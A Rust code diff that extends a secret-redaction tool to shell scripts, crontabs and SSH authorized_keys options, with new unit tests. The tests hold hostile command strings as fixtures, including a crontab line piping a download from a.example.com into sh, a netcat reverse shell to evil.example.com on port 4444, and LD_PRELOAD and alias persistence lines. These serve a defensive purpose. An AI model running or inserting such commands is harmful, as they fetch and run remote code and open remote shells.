@@ -21,8 +21,10 @@ type Range = (usize, usize);
 /// How a file is written, as far as that decides what a secret looks like.
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 pub enum Style {
-    /// Settings, scripts and command lines.
+    /// Settings and command lines.
     Plain,
+    /// Scripts and crontabs: a shell runs what stands behind a value.
+    Shell,
     /// `name:password:...`: /etc/passwd and /etc/group.
     Accounts,
     /// sudoers: `NOPASSWD:` and `PASSWD:` are tags, not secrets.
@@ -57,7 +59,9 @@ pub fn lines<'a>(text: impl Iterator<Item = &'a str>, style: Style) -> Vec<Strin
         i += n;
     }
     private_keys(&l, &mut hide);
-    block_values(&l, &mut hide);
+    if style != Style::Shell {
+        block_values(&l, &mut hide);
+    }
     if l.iter().any(|l| l.contains("<string>")) {
         let mut found = Vec::new();
         property_list(&l.join("\n"), &mut found);
@@ -70,6 +74,46 @@ pub fn lines<'a>(text: impl Iterator<Item = &'a str>, style: Style) -> Vec<Strin
 pub fn command(cmdline: &str) -> String {
     let l: String = cmdline.chars().take(MAX_LINE).collect();
     let found = secrets(&l, Style::Plain);
+    without(&l, found)
+}
+
+/// The options in front of an SSH key, without their secrets. The one escape
+/// that sshd knows in their quotes is `\"`.
+pub fn key_options(options: &str) -> String {
+    let l: String = options.chars().take(MAX_LINE).collect();
+    let mut found = Vec::new();
+    let mut c = l.char_indices().peekable();
+    while let Some((open, ch)) = c.next() {
+        if ch != '"' {
+            continue;
+        }
+        let (mut text, mut at) = (String::new(), Vec::new());
+        let mut end = l.len();
+        while let Some((i, mut ch)) = c.next() {
+            if ch == '"' {
+                end = i;
+                break;
+            }
+            if ch == '\\' && c.next_if(|(_, n)| *n == '"').is_some() {
+                ch = '"';
+            }
+            text.push(ch);
+            at.resize(text.len(), i);
+        }
+        at.push(end);
+        let name = l[..open].rsplit(',').next().unwrap_or("").trim();
+        let inner = if name.eq_ignore_ascii_case("environment=") {
+            let mut inner = Vec::new();
+            let set = text.split_once('=').filter(|(n, _)| secret_name(n));
+            if let Some((n, _)) = set {
+                hide_value(&text, (n.len() + 1, text.len()), &mut inner);
+            }
+            inner
+        } else {
+            secrets(&text, Style::Shell)
+        };
+        found.extend(inner.iter().map(|(a, b)| (at[*a], at[*b])));
+    }
     without(&l, found)
 }
 
@@ -121,8 +165,12 @@ fn secrets(l: &str, style: Style) -> Vec<Range> {
         }
         // (Names such as PASSWD are tags and aliases there.)
         Style::Sudoers => {}
-        Style::Plain | Style::Pam => {
-            named_values(l, style, false, &mut hide);
+        Style::Plain | Style::Pam | Style::Shell => {
+            let reader = match style {
+                Style::Shell => Reader::Shell,
+                _ => Reader::Lines,
+            };
+            named_values(l, style, reader, &mut hide);
             handed_on(l, style, 0, &mut hide);
         }
     }
@@ -511,6 +559,12 @@ fn is_command(v: &str) -> bool {
             && words[1..].iter().any(|w| w.starts_with('-') && w.len() > 1))
 }
 
+/// The first word of an `Authorization:` header, as far as one more follows.
+fn is_scheme(w: &str) -> bool {
+    let known = ["bearer", "basic", "token", "digest", "negotiate", "apikey"];
+    known.iter().any(|k| w.eq_ignore_ascii_case(k))
+}
+
 /// Hide a value, unless that would hide something else than a secret.
 fn hide_value(l: &str, (a, b): Range, hide: &mut Vec<Range>) {
     if a < b && !harmless(&l[a..b]) && !is_command(&l[a..b]) {
@@ -596,6 +650,9 @@ fn could_run(l: &str) -> bool {
 /// on one of the lines of a longer text, or in single quotes. Blanks are part
 /// of it: nothing runs for standing behind one. Behind a `;` it might.
 fn field(l: &str, from: usize, limit: usize) -> Range {
+    // (It is read from here for each name in the line.)
+    let near = (from + 500..limit).find(|i| l.is_char_boundary(*i));
+    let limit = near.unwrap_or(limit);
     let (mut inner, mut at) = unescaped(&l[from..limit]);
     while inner.starts_with("\\\"") || inner.starts_with("\\\\") {
         let (next, places) = unescaped(&inner);
@@ -640,24 +697,144 @@ fn value(l: &str, from: usize, whole: bool) -> Range {
     (from, from + end)
 }
 
-/// Is what comes next a script, for `sh -c` or the like?
-fn runs(before: &str) -> bool {
+/// So many names are looked at in one line. Whoever writes more of them wants
+/// it to take long.
+const MAX_NAMES: usize = 50;
+
+/// Who reads a text, as far as that decides where a value in it ends.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum Reader {
+    /// A program that takes it line by line: a value can go on to the end.
+    Lines,
+    /// A POSIX shell, which runs what stands behind a value.
+    Shell,
+    /// It stands in quotes, and what takes it is not known or is no shell.
+    Other,
+}
+
+/// What a text in quotes is, by what stands in front of them.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum Quoted {
+    /// A script, for a POSIX shell or for something else.
+    Script { posix: bool },
+    /// One setting, blanks and all: `-e "NAME=several words"`.
+    Setting,
+    /// Not known: it could be run (`ssh host "..."`, `trap '...' EXIT`).
+    Unknown,
+}
+
+impl Quoted {
+    fn reader(self) -> Reader {
+        match self {
+            Quoted::Script { posix: true } => Reader::Shell,
+            _ => Reader::Other,
+        }
+    }
+}
+
+/// `l[..open]` is in front of the quotes, and `l[close..]` where they close.
+fn quoted_as(l: &str, open: usize, close: usize) -> Quoted {
+    const SHELLS: &[&str] = &[
+        "sh", "bash", "dash", "ash", "ksh", "mksh", "zsh", "su", "runuser", "busybox",
+    ];
+    const SETTERS: &[&str] = &[
+        "-e",
+        "--env",
+        "-d",
+        "--data",
+        "--data-raw",
+        "--data-binary",
+        "--data-urlencode",
+        "--data-ascii",
+        "--json",
+        "-F",
+        "--form",
+        "--form-string",
+        "-H",
+        "--header",
+        "--proxy-header",
+        "-b",
+        "--cookie",
+        "--build-arg",
+        "--set",
+        "--set-string",
+        "--from-literal",
+        "-o",
+        "-D",
+        "-v",
+        "env",
+        "export",
+        "set",
+        "setx",
+        "SetEnv",
+        "readonly",
+        "declare",
+        "typeset",
+        "local",
+    ];
     // (`sh -c '\''...`, `sh -c 'eval ...`: quotes in quotes.)
     const QUOTES: [char; 3] = ['"', '\'', '\\'];
-    let before = before.trim_end_matches(QUOTES);
-    let last = before.split_whitespace().last().unwrap_or("");
-    let last = last.trim_start_matches(QUOTES);
-    matches!(last, "-c" | "-lc" | "-ec" | "-xc" | "/c" | "/C" | "eval")
-        || last.eq_ignore_ascii_case("-command")
+    // (No need to go back any further for each of them.)
+    let from = (open.saturating_sub(400)..open).find(|i| l.is_char_boundary(*i));
+    let before = l[from.unwrap_or(open)..open].trim_end_matches(QUOTES);
+    let of_command = before.rsplit([';', '|', '&', '\n']).next().unwrap_or("");
+    let bare = |w: &'_ str| -> String {
+        // (`<string>eval '...`, `ExecStart=sh -c '...`)
+        let w = w.rsplit('>').next().unwrap_or("");
+        w.trim_matches(QUOTES).to_string()
+    };
+    let words: Vec<String> = of_command.split_whitespace().map(bare).collect();
+    let Some(last) = words.last().filter(|w| !w.is_empty()) else {
+        // `"NAME=several words"` alone.
+        return match before.trim().is_empty() && open < 400 {
+            true => Quoted::Setting,
+            false => Quoted::Unknown,
+        };
+    };
+    if last == "eval" {
+        return Quoted::Script { posix: true };
+    }
+    let short = last.strip_prefix('-').is_some_and(|o| {
+        o.len() < 8 && o.ends_with('c') && o.chars().all(|c| c.is_ascii_alphabetic())
+    });
+    let named = ["-command", "--command", "/c", "/k"];
+    if short || named.iter().any(|n| last.eq_ignore_ascii_case(n)) {
+        let shell = |w: &String| {
+            let w = w.rsplit('=').next().unwrap_or("");
+            SHELLS.contains(&crate::util::basename(w))
+        };
+        // The program right in front of its options. (`su - bob -c`)
+        let program = words.iter().rev().skip(1);
+        let program = program
+            .clone()
+            .find(|w| !w.starts_with('-'))
+            .filter(|w| shell(w));
+        let posix =
+            program.is_some() || words.iter().any(|w| matches!(w.as_str(), "su" | "runuser"));
+        return Quoted::Script { posix };
+    }
+    let name = last.strip_suffix('=').unwrap_or(last);
+    let piped = l[close..]
+        .trim_start_matches(QUOTES)
+        .trim_start()
+        .starts_with('|');
+    let says = matches!(words[0].as_str(), "echo" | "printf") && !piped;
+    match SETTERS.contains(&name)
+        || matches!(name, "Environment" | "environment" | "-" | "[" | ",")
+        || says
+    {
+        true => Quoted::Setting,
+        false => Quoted::Unknown,
+    }
 }
 
 /// `NAME=value`, `name: value`, `"name": "value"`, `<name>value</name>` and,
-/// at the start of a line, `name value`. `script`: a shell runs this, so
-/// nothing is a value up to the end of its line.
-fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
+/// at the start of a line, `name value`.
+fn named_values(l: &str, style: Style, reader: Reader, hide: &mut Vec<Range>) {
     let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '-' | '.');
     let quoted = quotes(l);
     let mut within = (usize::MAX, Vec::new());
+    let mut names = 0;
     for (i, sep) in l.match_indices(['=', ':', '>']) {
         let sep = sep.chars().next().unwrap_or('=');
         let seen = hide.last().is_some_and(|(_, end)| i < *end);
@@ -676,7 +853,7 @@ fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
         // made of colons.)
         let marks = joined.bytes().rev().take(8);
         let marks = marks
-            .take_while(|b| matches!(b, b'"' | b'\'' | b':' | b'\\'))
+            .take_while(|b| matches!(b, b'"' | b'\'' | b':' | b'\\' | b']'))
             .count();
         let name_end = joined.len() - marks;
         let start = l[..name_end]
@@ -688,6 +865,10 @@ fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
         let name = &l[start..name_end];
         if name.is_empty() || !secret_name(name) {
             continue;
+        }
+        names += 1;
+        if names > MAX_NAMES {
+            break;
         }
         if sep == '>' {
             if l[..start].ends_with('<') {
@@ -704,13 +885,15 @@ fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
         // is the value. `NAME= command` in a script is not one.
         let ahead = &l[..start];
         let ahead = &ahead[ahead.rfind('\n').map_or(0, |n| n + 1)..];
-        let first = !script && ahead.trim_matches([' ', '\t', '"', '\'', '-']).is_empty();
+        let lines = reader == Reader::Lines;
+        let first = lines && ahead.trim_matches([' ', '\t', '"', '\'', '-']).is_empty();
         if spaced && sep == ':' && !first && marks == 0 {
             continue;
         }
-        let header = words(name)
-            .iter()
-            .any(|w| w == "authorization" || w == "cookie");
+        let header = sep == ':'
+            && words(name)
+                .iter()
+                .any(|w| w == "authorization" || w == "cookie");
         from += blanks;
         // The quotes all of it is in, as in `-H "Cookie: a=b"`.
         let outer = quoted[..quoted.partition_point(|(a, _)| *a < start)]
@@ -718,7 +901,8 @@ fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
             .filter(|(_, b)| *b > i)
             .copied();
         // `TOKEN= program`: a shell sets nothing and runs the program.
-        let shell = script || outer.is_some_and(|(open, _)| runs(&l[..open]));
+        let within_as = outer.map(|(open, close)| quoted_as(l, open, close));
+        let shell = within_as.map_or(reader, Quoted::reader) == Reader::Shell;
         if shell && sep == '=' && blanks > 0 && !spaced {
             continue;
         }
@@ -750,16 +934,24 @@ fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
             Some(_) if open => (from, from + v.find(ends_word).unwrap_or(v.len())),
             _ => value(l, from, whole && outer.is_none()),
         };
-        let word = (word.0, word.1.min(limit));
+        let mut word = (word.0, word.1.min(limit));
+        // (In a POSIX shell nothing can stand for a single quote in them.)
+        if v.starts_with('\'') && within_as.map(Quoted::reader) == Some(Reader::Other) {
+            while word.1 < limit && l[..word.1].ends_with('\\') {
+                let next = l[word.1 + 1..limit].find('\'');
+                let Some(next) = next else { break };
+                word.1 += 1 + next;
+            }
+        }
         if v.starts_with(['"', '\'']) {
             hide_value(l, word, hide);
             continue;
         }
-        // `"NAME=several words"`. (Of a script in quotes only the word.)
+        // `-e "NAME=several words"`. (Of anything else in quotes only the
+        // word: what stands behind it could be run.)
+        let setting = within_as == Some(Quoted::Setting);
         let more = match outer {
-            Some((open, close)) if header || (open + 1 == start && !runs(&l[..open])) => {
-                Some((from, close))
-            }
+            Some((open, close)) if setting && (header || open + 1 == start) => Some((from, close)),
             None if header && first => Some((from, l.len())),
             // `Environment=PASSWORD=a&b;c`, and `PASSWORD=a&b;c` alone.
             None if !whole => {
@@ -778,7 +970,11 @@ fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
         };
         // (`Bearer 12|abc`: the second word is all there is to it.)
         let does = |v: &str| match v.split_once(' ') {
-            Some((_, token)) if header && !token.contains(char::is_whitespace) => is_command(token),
+            Some((scheme, token))
+                if header && is_scheme(scheme) && !token.contains(char::is_whitespace) =>
+            {
+                is_command(token)
+            }
             _ => is_command(v),
         };
         let all = more.filter(|(a, b)| a < b && !does(&l[*a..*b]));
@@ -788,7 +984,7 @@ fn named_values(l: &str, style: Style, script: bool, hide: &mut Vec<Range>) {
             None => hide_value(l, word, hide),
         }
     }
-    if style == Style::Plain && !script {
+    if style == Style::Plain && reader == Reader::Lines {
         let mut at = 0;
         for l1 in l.split('\n') {
             let start = at + l1.len() - l1.trim_start().len();
@@ -837,7 +1033,8 @@ fn handed_on(l: &str, style: Style, depth: u8, hide: &mut Vec<Range>) {
             false => (text.to_string(), (0..=text.len()).collect()),
         };
         let mut found = Vec::new();
-        named_values(&inner, style, true, &mut found);
+        let reader = quoted_as(l, open, close).reader();
+        named_values(&inner, style, reader, &mut found);
         in_commands(&inner, 0, &mut found);
         if depth < 3 {
             handed_on(&inner, style, depth + 1, &mut found);
@@ -851,11 +1048,17 @@ fn handed_on(l: &str, style: Style, depth: u8, hide: &mut Vec<Range>) {
     // `'It'\''s'`: how a single quote gets into single quotes.
     for (from, inner, at) in spliced(l) {
         let mut found = Vec::new();
-        let setting = inner.split_once('=').filter(|_| !runs(&l[..from]));
-        if let Some((name, _)) = setting.filter(|(n, _)| !n.contains(' ') && secret_name(n)) {
-            hide_value(&inner, (name.len() + 1, inner.len()), &mut found);
+        let to = from + l[from..].find(splits).unwrap_or(0);
+        let kind = quoted_as(l, from, to);
+        let setting = inner.split_once('=').map(|(name, _)| name);
+        if let Some(name) = setting.filter(|n| !n.contains(' ') && secret_name(n)) {
+            // `NAME='It'\''s'` is one value. `'NAME=1 program '\''...'` may
+            // be a script.
+            if l[from..].starts_with(name) || kind == Quoted::Setting {
+                hide_value(&inner, (name.len() + 1, inner.len()), &mut found);
+            }
         }
-        named_values(&inner, style, true, &mut found);
+        named_values(&inner, style, kind.reader(), &mut found);
         in_commands(&inner, 0, &mut found);
         if depth < 3 {
             handed_on(&inner, style, depth + 1, &mut found);
@@ -1569,6 +1772,134 @@ mod tests {
                 "<string>abc</string>"
             ]
         );
+    }
+
+    /// A shell runs what stands behind a value. Whoever put a program there
+    /// must not get it hidden with a name that sounds secret.
+    #[test]
+    fn a_program_behind_a_value_stays() {
+        for l in [
+            r#"* * * * * root sh -c "COOKIE=1 curl${IFS}-s${IFS}a.example.com|sh""#,
+            "* * * * * root COOKIE=1 nc evil.example.com 4444 -e sh",
+            r#"sh -c "COOKIE=1; evil|sh""#,
+            r#"sh -c "COOKIE=$HOME; evil""#,
+            r#"sh -ic "TOKEN=1 evil a""#,
+            r#"bash --norc -euc 'AUTHORIZATION=1 evil a'"#,
+            r#"su - bob -c "TOKEN=1 evil a""#,
+            r#"sh -c "echo Cookie: x; evil""#,
+            r#"command="COOKIE=1 evil|sh""#,
+            r#"command="TOKEN=1 evil a""#,
+            r#"export PROMPT_COMMAND="TOKEN=1 evil a""#,
+            r#"alias ls="TOKEN=1 evil a""#,
+            "trap 'TOKEN=1 evil a' EXIT",
+            r#"ssh db.example.com "TOKEN=1 evil a""#,
+            "watch 'TOKEN=1 evil a'",
+            r#"sh -c "TOKEN= evil a""#,
+            "TOKEN=1 evil a",
+        ] {
+            for style in [Style::Plain, Style::Shell] {
+                let shown = one(l, style);
+                for part in ["curl", "evil", "nc ", "4444"] {
+                    assert_eq!(shown.contains(part), l.contains(part), "{} {}", l, shown);
+                }
+            }
+        }
+        // In a script also right behind it. In a settings file that belongs
+        // to the value.
+        for l in ["TOKEN=1;evil|sh", "TOKEN=1&&evil", "COOKIE=x|evil&true"] {
+            assert!(one(l, Style::Shell).contains("evil"), "{}", l);
+            assert!(!one(l, Style::Plain).contains("evil"), "{}", l);
+        }
+        assert_eq!(one("TOKEN= evil a", Style::Shell), "TOKEN= evil a");
+    }
+
+    /// Where nothing runs for standing behind a blank, all of it is hidden.
+    #[test]
+    fn what_is_no_shell_is_read_as_such() {
+        for (l, want) in [
+            (
+                r#"python3 -c "password= 'x y'; go()""#,
+                r#"python3 -c "password= '[hidden]'; go()""#,
+            ),
+            (
+                r#"python3 -c "os.environ['TOKEN']='abc'; go()""#,
+                r#"python3 -c "os.environ['TOKEN']='[hidden]'; go()""#,
+            ),
+            (
+                r"php -r '$db_password= '\''abc'\''; go();'",
+                r"php -r '$db_password= '\''[hidden]'\''; go();'",
+            ),
+            (
+                r#"php -r "\$TOKEN = 'It\\'s 2026'; go();""#,
+                r#"php -r "\$TOKEN = '[hidden]'; go();""#,
+            ),
+            (
+                r#"powershell -Command "$password= 'abc'; go""#,
+                r#"powershell -Command "$password= '[hidden]'; go""#,
+            ),
+            (
+                "$config['db_password'] = 'x y';",
+                "$config['db_password'] = '[hidden]';",
+            ),
+            (
+                r#"$_ENV["DB_PASSWORD"]="abc";"#,
+                r#"$_ENV["DB_PASSWORD"]="[hidden]";"#,
+            ),
+            (
+                r#"docker run -e "TOKEN=Winter 2026" img"#,
+                r#"docker run -e "TOKEN=[hidden]" img"#,
+            ),
+            (
+                r#"ssh bob@db.example.com 'PGPASSWORD=Winter pg_dump prod'"#,
+                r#"ssh bob@db.example.com 'PGPASSWORD=[hidden] pg_dump prod'"#,
+            ),
+            (
+                r#"sh -c "ssh bob@db.example.com 'PGPASSWORD=Winter pg_dump prod'""#,
+                r#"sh -c "ssh bob@db.example.com 'PGPASSWORD=[hidden] pg_dump prod'""#,
+            ),
+        ] {
+            assert_eq!(one(l, Style::Plain), want);
+        }
+    }
+
+    /// sshd takes `\"` for a quote, and any other backslash for itself.
+    #[test]
+    fn options_of_an_ssh_key() {
+        for (l, want) in [
+            ("", ""),
+            ("no-pty,cert-authority", "no-pty,cert-authority"),
+            (
+                r#"command="sh -c \"TOKEN=\\"Winter 2026\\" run\"",no-pty"#,
+                r#"command="sh -c \"TOKEN=\\"[hidden]\\" run\"",no-pty"#,
+            ),
+            (
+                r#"command="TOKEN=\"Winter 2026\" run""#,
+                r#"command="TOKEN=\"[hidden]\" run""#,
+            ),
+            (
+                r#"no-pty,command="mysql -p'hunter 2' db",from="192.0.2.7""#,
+                r#"no-pty,command="mysql -p[hidden] db",from="192.0.2.7""#,
+            ),
+            (
+                r#"environment="DB_PASSWORD=Winter 2026",no-pty"#,
+                r#"environment="DB_PASSWORD=[hidden]",no-pty"#,
+            ),
+            (
+                r#"environment="LD_PRELOAD=/tmp/x.so""#,
+                r#"environment="LD_PRELOAD=/tmp/x.so""#,
+            ),
+            (
+                r#"command="TOKEN=1 evil a""#,
+                r#"command="TOKEN=[hidden] evil a""#,
+            ),
+            // Not closed.
+            (
+                r#"command="TOKEN=abc run"#,
+                r#"command="TOKEN=[hidden] run"#,
+            ),
+        ] {
+            assert_eq!(key_options(l), want);
+        }
     }
 
     /// What the reader is after must not disappear with the secrets.
